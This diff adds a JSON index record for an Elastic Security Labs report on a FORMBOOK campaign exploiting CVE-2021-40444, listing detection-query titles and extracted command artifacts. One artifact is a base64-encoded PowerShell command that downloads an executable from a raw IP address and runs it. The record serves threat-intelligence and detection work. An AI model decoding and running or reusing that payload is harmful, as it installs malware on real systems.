@@ -1,0 +1,42 @@
+{
+ "id": "2022-06-07-elastic-labs-formbook-adopts-cab-less-approach",
+ "source": "elastic-labs",
+ "sourceName": "Elastic Security Labs",
+ "title": "FORMBOOK Adopts CAB-less Approach",
+ "url": "https://www.elastic.co/security-labs/threat-command/formbook-adopts-cab-less-approach",
+ "published": "2022-06-07",
+ "summary": "Campaign research and analysis of an observed FORMBOOK intrusion attempt.",
+ "techniques": [],
+ "cves": [
+  "CVE-2021-40444"
+ ],
+ "queries": [
+  {
+   "language": "EQL",
+   "title": "This query will identify the CVE-2021-40444 exploit attempt from a malicious Access, Publisher, PowerPoint, or Word document",
+   "tables": []
+  },
+  {
+   "language": "YARA",
+   "title": "We have created a YARA rule to identify this FORMBOOK activity",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"UEsDBBQAAAAIAFCELVO0gTweZgEAAIgFAAATAAAAW0NvbnRlbnRfVHlwZXNdLnhtbLVUyWrDMBC9F/oPRtdgK+...truncated...\" | base64 -D -o email-attachment",
+   "program": "echo",
+   "truncated": true,
+   "section": "Testing phase"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"aQBlAHgAIAAoACgAbgBlAHcALQBvAGIAagBlAGMAdAAgAHMAeQBzAHQAZQBtAC4AbgBlAHQALgB3AGUAYgBjAGwAaQBlAG4AdAApAC4AZABvAHcAbgBsAG8AYQBkAGYAaQBsAGUAKAAiAGgAdAB0AHAAOgAvAC8AMQAwADQALgAyADQANAAuADcAOAAuADEANwA3AC8AYQBiAGIAMAAxAC4AZQB4AGUAIgAsACIAJABlAG4AdgA6AEwATwBDAEEATABBAFAAUABEAEEAVABBAFwAZABsAGwAaABvAHMAdABTAHYAYwAuAGUAeABlACIAKQApADsAUwB0AGEAcgB0AC0AUAByAG8AYwBlAHMAcwAgACIAJABlAG4AdgA6AEwATwBDAEEATABBAFAAUABEAEEAVABBAFwAZABsAGwAaABvAHMAdABTAHYAYwAuAGUAeABlACIA\"\\ | base64 -D",
+   "program": "echo",
+   "section": "Profile.rar"
+  }
+ ]
+}
